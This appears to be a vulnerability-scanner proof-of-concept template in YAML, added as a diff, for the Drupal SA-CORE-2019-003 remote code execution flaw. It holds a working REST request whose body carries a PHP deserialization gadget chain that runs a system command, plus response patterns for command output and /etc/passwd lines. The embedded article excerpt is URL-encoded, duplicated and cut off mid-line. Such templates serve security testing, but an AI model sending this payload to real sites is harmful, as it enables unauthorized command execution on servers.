@@ -1,0 +1,132 @@
+Id:
+VulnIde: 'vuln-Tss-19218'
+Name: '【技术分享】SA-CORE-2019-003：Drupal 远程命令执行分析'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/drupal/user/register?_format=hal_json'
+    Headers: |-
+      Content-Type: application/hal+json
+      Postman-Token: 258f5d68-a142-4837-b76c-b15807e84bdb
+    PostData: |-
+      {
+      "link": [{"options":"O:24:"GuzzleHttp\Psr7\FnStream":2:{s:33:"u0000GuzzleHttp\Psr7\FnStreamu0000methods";a:1:{s:5:"close";a:2:{i:0;O:23:"GuzzleHttp\HandlerStack":3:{s:32:"u0000GuzzleHttp\HandlerStacku0000handler";s:2:"id";s:30:"u0000GuzzleHttp\HandlerStacku0000stack";a:1:{i:0;a:1:{i:0;s:6:"system";}}s:31:"u0000GuzzleHttp\HandlerStacku0000cached";b:0;}i:1;s:7:"resolve";}}s:9:"_fn_close";a:2:{i:0;r:4;i:1;s:7:"resolve";}}"}],
+      "title": ["bbb"],
+      "username": "213",
+      "password": "EqLp7rhVvsh3fhPPsJBP",
+      "email": "c1tas@c1tas.com",
+      "_links": {
+      "type": {"href": "http://127.0.0.1/drupal/rest/type/shortcut/default"}
+      }
+      }------WebKitFormBoundary7MA4YWxkTrZu0gW--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】【技术分享】SA-CORE-2019-003：Drupal 远程命令执行分析
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E【技术分享】SA-CORE-2019-003：Drupal 远程命令执行分析%3C/h1%3E
+  %3Cp%3E原创 c1tas 安全客 2022-06-27 10:00%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833532106019.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833532604364.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E环境配置%3C/p%3E
+  %3Cp%3E此处针对于版本%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E# git logcommit 74e8c2055b33cb8794a7b53dc79b5549ce824bb3 (HEAD, tag: 8.6.9)
+  %3C/pre%3E
+  %3Cp%3E好的环境也就漏洞分析的一大半%3C/p%3E
+  %3Cp%3Edrupal 的 rest 功能有点僵硬%3C/p%3E
+  %3Cp%3E需满足的条件如下%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833533949769.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E管理界面这两个都得安排上%3C/p%3E
+  %3Cp%3E但其实你会发现你安装了 drupal 你却没有 restui 这个东西%3C/p%3E
+  %3Cp%3E到这里下载 解压%3C/p%3E
+  %3Cp%3E%3Ca href="https://www.drupal.org/project/restui"%3Ehttps://www.drupal.org/project/restui%3C/a%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833533300747.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E放置于此。 为什么呢，你看看这个 README.txt%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833534928041.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E悟道%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/17458335359
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-49632）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=149632
+  https://github.com/gelusus/wxvl
+  https://www.drupal.org/project/restui
+  https://www.drupal.org/project/restui%3C/a%3E%3C/p%3E
+  https://mp.weixin.qq.com/s?__biz=MzI5ODk3OTM1Ng==&mid=2247488600&idx=2&sn=de0b6554acfcf1e250dc5382b3034236&scene=21#wechat_redirect
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 【技术分享】SA-CORE-2019-003：Drupal 远程命令执行分析
+    Description: |
+      【语料描述】【技术分享】SA-CORE-2019-003：Drupal 远程命令执行分析
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E【技术分享】SA-CORE-2019-003：Drupal 远程命令执行分析%3C/h1%3E
+      %3Cp%3E原创 c1tas 安全客 2022-06-27 10:00%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833532106019.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833532604364.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E环境配置%3C/p%3E
+      %3Cp%3E此处针对于版本%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E# git logcommit 74e8c2055b33cb8794a7b53dc79b5549ce824bb3 (HEAD, tag: 8.6.9)
+      %3C/pre%3E
+      %3Cp%3E好的环境也就漏洞分析的一大半%3C/p%3E
+      %3Cp%3Edrupal 的 rest 功能有点僵硬%3C/p%3E
+      %3Cp%3E需满足的条件如下%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833533949769.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E管理界面这两个都得安排上%3C/p%3E
+      %3Cp%3E但其实你会发现你安装了 drupal 你却没有 restui 这个东西%3C/p%3E
+      %3Cp%3E到这里下载 解压%3C/p%3E
+      %3Cp%3E%3Ca href="https://www.drupal.org/project/restui"%3Ehttps://www.drupal.org/project/restui%3C/a%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833533300747.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E放置于此。 为什么呢，你看看这个 README.txt%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745833534928041.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E悟道%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/17458335359
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-49632）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-49632)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-49632). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
